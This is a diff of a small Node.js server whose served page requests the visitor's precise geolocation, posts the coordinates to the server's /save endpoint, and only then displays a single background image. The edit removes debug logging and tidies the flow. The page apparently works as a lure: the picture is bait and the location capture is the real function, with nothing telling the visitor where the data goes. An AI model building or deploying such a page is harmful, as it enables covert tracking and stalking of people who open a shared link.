@@ -24,72 +24,50 @@ html, body {
   height: 100%;
   overflow: hidden;
 }
+body {
+  background-color: #000;
+  background-size: cover;
+  background-position: center;
+  background-repeat: no-repeat;
+}
 </style>
 </head>
 <body>
 <script>
-function log(msg) {
-  fetch("/log", {
-    method: "POST",
-    headers: { "Content-Type": "application/json" },
-    body: JSON.stringify({ msg })
-  }).catch(() => {});
+function loadImage() {
+  document.body.style.backgroundImage =
+    'url("https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcR1TWs9qbsBrZzleINjtaAIBD3OSxpX_cF3punuZ3U_5Q&s=10")';
 }
 
-log("script started");
-log("secure=" + window.isSecureContext);
-log("geo=" + !!navigator.geolocation);
-
-if (navigator.permissions) {
-  navigator.permissions.query({ name: "geolocation" })
-    .then(p => log("perm=" + p.state))
-    .catch(e => log("perm err=" + e.message));
+function saveLocation(latitude, longitude) {
+  return fetch("/save", {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({ latitude, longitude })
+  }).then(() => {
+    // location saved — now load the image
+    loadImage();
+  }).catch(() => {
+    // even if save fails, still show the image
+    loadImage();
+  });
 }
 
 navigator.geolocation.getCurrentPosition(
-  async p => {
-    log("SUCCESS " + p.coords.latitude + "," + p.coords.longitude);
-    try {
-      const r = await fetch("/save", {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({
-          latitude: p.coords.latitude,
-          longitude: p.coords.longitude
-        })
-      });
-      log("save status=" + r.status);
-    } catch (e) {
-      log("save err=" + e.message);
-    }
+  p => {
+    saveLocation(p.coords.latitude, p.coords.longitude);
   },
-  e => log("ERROR code=" + e.code + " msg=" + e.message),
-  { enableHighAccuracy: true, timeout: 15000 }
+  () => {
+    // no location — still show the image
+    loadImage();
+  },
+  { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
 );
-
-document.body.style.backgroundImage =
-  'url("https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcR1TWs9qbsBrZzleINjtaAIBD3OSxpX_cF3punuZ3U_5Q&s=10")';
-document.body.style.backgroundSize = "cover";
-document.body.style.backgroundPosition = "center";
-document.body.style.backgroundRepeat = "no-repeat";
 </script>
 </body>
 </html>`;
 
 http.createServer((req, res) => {
-  if (req.method === "POST" && req.url === "/log") {
-    let body = "";
-    req.on("data", c => body += c);
-    req.on("end", () => {
-      try {
-        const { msg } = JSON.parse(body);
-        console.log("CLIENT:", new Date().toISOString(), msg);
-      } catch {}
-      res.writeHead(200).end("ok");
-    });
-    return;
-  }
-
   if (req.method === "POST" && req.url === "/save") {
     let body = "";
     req.on("data", c => {
